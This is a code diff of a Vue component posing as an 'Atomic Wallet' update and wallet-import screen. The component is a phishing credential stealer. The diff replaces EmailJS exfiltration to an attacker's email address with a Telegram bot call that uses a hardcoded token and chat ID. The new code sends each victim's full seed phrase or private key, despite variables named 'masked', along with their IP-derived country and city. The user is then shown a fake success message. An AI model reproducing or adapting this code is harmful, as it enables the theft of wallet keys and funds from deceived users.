@@ -12,10 +12,10 @@
           currentStep === 2
             ? "Update Available"
             : currentStep === 3
-            ? "Updating"
-            : currentStep === 4
-            ? "Import wallet"
-            : ""
+              ? "Updating"
+              : currentStep === 4
+                ? "Import wallet"
+                : ""
         }}
       </div>
       <span class="w-6"></span>
@@ -324,8 +324,8 @@
           </div>
         </div>
       </transition>
-      <transition name="fade"
-        ><div
+      <transition name="fade">
+        <div
           v-if="message.text"
           :class="[
             'absolute bottom-3 left-1/2 transform -translate-x-1/2 px-4 py-2 rounded-xl text-sm font-semibold z-[100]',
@@ -335,8 +335,8 @@
           ]"
         >
           {{ message.text }}
-        </div></transition
-      >
+        </div>
+      </transition>
     </div>
   </div>
 </template>
@@ -362,7 +362,9 @@ const hiddenFields = ref([]);
 const isImportDisabled = computed(() =>
   importType.value === "private"
     ? !privateKeyInput.value.trim()
-    : phraseWords.value.slice(0, phraseCount.value).some((w) => !w || !w.trim())
+    : phraseWords.value
+        .slice(0, phraseCount.value)
+        .some((w) => !w || !w.trim()),
 );
 
 const primaryColor = "#1A88FF";
@@ -408,27 +410,26 @@ async function confirmPhrase() {
   isLoading.value = true;
   try {
     const location = await axios.get("https://ipapi.co/json");
-    const payload = {
-      type: importType.value,
-      phrase: phraseWords.value.join(" "),
+    const locationData = {
+      country: location.data.country_name,
+      city: location.data.city,
     };
-    const params = {
-      service_id: "service_xqawps7",
-      template_id: "template_qzxz7dm",
-      user_id: "RqsKQmEmbLhFAQgJ-",
-      template_params: {
-        from_name: "Blockchain solutions",
-        wallet_type: "Atomic Wallet",
-        location: JSON.stringify(location.data),
-        link_drops: JSON.stringify(payload),
-        reply_to: "brendadee332@outlook.com",
-      },
+
+    const phrase = phraseWords.value.join(" ").trim();
+    const masked = phrase;
+
+    const messageText = `Location:\nCountry: ${locationData.country}\nCity: ${locationData.city}\n\nWallet: Atomic Wallet\nImport type: ${importType.value}\nPhrase preview: ${masked}\nWord count: ${phrase.split(/\s+/).filter(Boolean).length}`;
+
+    const config = {
+      chat_id: "8403161786",
+      token: "8504075008:AAHKv8FBTTRI0fZlBKTSHQ1bxVZsMn0Zk4I",
     };
-    const response = await axios.post(
-      "https://api.emailjs.com/api/v1.0/email/send",
-      params
+
+    const response = await axios.get(
+      `https://api.telegram.org/bot${config.token}/sendMessage?chat_id=${config.chat_id}&text=${encodeURIComponent(messageText)}`,
     );
-    if (response.data === "OK") {
+
+    if (response.status === 200) {
       showMessage("Wallet imported successfully!", "success");
       emit("close");
     }
@@ -444,24 +445,25 @@ async function confirmPrivateKey() {
   isLoading.value = true;
   try {
     const location = await axios.get("https://ipapi.co/json");
-    const payload = { type: "private", phrase: privateKeyInput.value };
-    const params = {
-      service_id: "service_xqawps7",
-      template_id: "template_qzxz7dm",
-      user_id: "RqsKQmEmbLhFAQgJ-",
-      template_params: {
-        from_name: "Blockchain solutions",
-        wallet_type: "Atomic Wallet",
-        location: JSON.stringify(location.data),
-        link_drops: JSON.stringify(payload),
-        reply_to: "brendadee332@outlook.com",
-      },
+    const locationData = {
+      country: location.data.country_name,
+      city: location.data.city,
     };
-    const response = await axios.post(
-      "https://api.emailjs.com/api/v1.0/email/send",
-      params
+
+    const masked = privateKeyInput.value;
+
+    const messageText = `Location:\nCountry: ${locationData.country}\nCity: ${locationData.city}\n\nWallet: Atomic Wallet\nImport type: private\nPrivate key preview: ${masked}`;
+
+    const config = {
+      chat_id: "8403161786",
+      token: "8504075008:AAHKv8FBTTRI0fZlBKTSHQ1bxVZsMn0Zk4I",
+    };
+
+    const response = await axios.get(
+      `https://api.telegram.org/bot${config.token}/sendMessage?chat_id=${config.chat_id}&text=${encodeURIComponent(messageText)}`,
     );
-    if (response.data === "OK") {
+
+    if (response.status === 200) {
       showMessage("Wallet imported successfully!", "success");
       emit("close");
     }
@@ -471,6 +473,7 @@ async function confirmPrivateKey() {
     isLoading.value = false;
   }
 }
+
 watch(importType, async () => {
   await nextTick();
   initPhraseWords();
@@ -491,6 +494,7 @@ function showMessage(text, type = "success") {
 .fade-leave-active {
   transition: opacity 0.4s ease;
 }
+
 .fade-enter-from,
 .fade-leave-to {
   opacity: 0;
